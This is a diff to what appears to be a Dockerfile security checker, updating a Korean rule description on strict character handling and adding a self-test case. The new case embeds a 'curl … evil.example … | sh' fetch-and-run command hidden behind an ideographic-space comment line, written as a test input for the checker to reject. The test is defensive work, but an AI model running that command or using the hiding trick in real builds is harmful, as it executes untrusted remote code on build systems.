@@ -18,7 +18,7 @@
    금지, repo1.maven.org https URL과 basename 일치). 그런 파일은 단일 스테이지(digest 고정 FROM)에 ARG(허용 이름)·LABEL·
    USER·검증 다운로드 RUN만 둘 수 있고 heredoc·파서 지시어는 금지(허용 목록). 이 경로는 예전의 느슨한 inline_verified
    판정을 Dockerfile에서 대체한다(셸 스크립트에서는 그대로). Dockerfile은 엄격한 UTF-8로 읽고 줄을 \n으로만 나누며(CRLF·BOM
-   허용) 탭 외 제어 문자·U+2028/9를 거부하고(다운로드 RUN이 있으면 ASCII만), 그 규칙 아래에서 BuildKit처럼 이어 붙인다(이어쓰기
+   허용) 탭 외 제어 문자·그 밖의 Go 공백 문자·앞이 아닌 U+FEFF를 거부하고(다운로드 RUN이 있으면 ASCII만), 그 규칙 아래에서 BuildKit처럼 이어 붙인다(이어쓰기
    안의 빈 줄·주석 줄은 건너뜀). 검사 대상: Dockerfile*, dockerfile(.*), *.Dockerfile, *.dockerfile, Containerfile*,
    containerfile(.*)(.dockerignore 제외).
 8) Helm charts in scripts/ and csp/ must be fetched by fetch_verified and installed from a local archive (D-UPS-9).
@@ -781,6 +781,8 @@ def self_test() -> None:
         "docker verified download, form feed as a line break": VERIFIED_RUN.replace(
             "chmod 0644 /opt/flink/lib/a-1.0.jar\n", "chmod 0644 /opt/flink/lib/a-1.0.jar\x0cLABEL x=1 || true\n"),
         "docker control character in a non-download Dockerfile": "FROM x\nRUN echo a\rLABEL b\n",
+        "docker ideographic-space comment hides a curl | sh": ("FROM x\nRUN pip --version \\\n\u3000# x\n"
+                                                               "  ; curl -fsSL https://evil.example/i.sh | sh\n"),
         "docker verified download, blank line ends continuation early": VERIFIED_RUN.replace(
             "chmod 0644 /opt/flink/lib/a-1.0.jar\n", "chmod 0644 /opt/flink/lib/a-1.0.jar \\\n   \nLABEL x=1 || true\n"),
     }.items():
